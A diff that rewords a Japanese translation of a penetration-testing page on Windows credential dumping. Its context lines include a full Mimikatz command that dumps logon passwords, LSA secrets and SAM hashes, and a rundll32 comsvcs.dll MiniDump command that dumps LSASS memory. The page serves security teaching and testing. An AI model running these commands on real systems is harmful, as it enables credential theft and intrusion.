@@ -18,7 +18,7 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**Mimikatzでできるほかのことについては** [**こちらのページ**](credentials-mimikatz.md)をご覧ください。
+**Mimikatzでできるその他のことは** [**このページ**](credentials-mimikatz.md)でご覧ください。
 
 ### Invoke-Mimikatz
 
@@ -94,7 +94,7 @@ mimikatz # sekurlsa::logonPasswords
 rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 ```
 
-**このプロセスは** [**lssasy**](https://github.com/Hackndo/lsassy)を使って自動化できます。
+**このプロセスは次を使って自動化できます** [**lssasy**](https://github.com/Hackndo/lsassy)。
 
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**タスク マネージャーを使って lsass をダンプする**
 
@@ -566,7 +566,7 @@ NCryptSignHash(...)
 
 - [1] [Unit 42 – 高価値セクターを標的とした、長年にわたり検知されなかった作戦の調査](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
 - [2] [0xdf – HTB/VulnLab JobTwo：SMTP経由のWord VBAマクロフィッシング → hMailServerの認証情報復号 → Veeam CVE-2023-27532によるSYSTEM権限取得](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
-- [3] [Check Point Research – Ink Dragonの内部：ステルス性の高い攻撃作戦のリレーネットワークと内部の仕組みを解明](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
+- [3] [チェック・ポイント・リサーチ – Ink Dragonの内部：ステルス性の高い攻撃作戦のリレーネットワークと内部構造を解明](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
 - [4] [Unit 42 – パスキーを突破せよ：パスワードレス認証における新たな攻撃対象領域](https://unit42.paloaltonetworks.com/passwordless-authentication-security-risks/)
 - [5] [Chromium – `webauthn_credential_specifics.proto`](https://chromium.googlesource.com/chromium/src/+/main/components/sync/protocol/webauthn_credential_specifics.proto)
 - [6] [Microsoft – `NCryptCreatePersistedKey` / CNGキー ストレージ](https://learn.microsoft.com/en-us/windows/win32/api/ncrypt/nf-ncrypt-ncryptcreatepersistedkey)
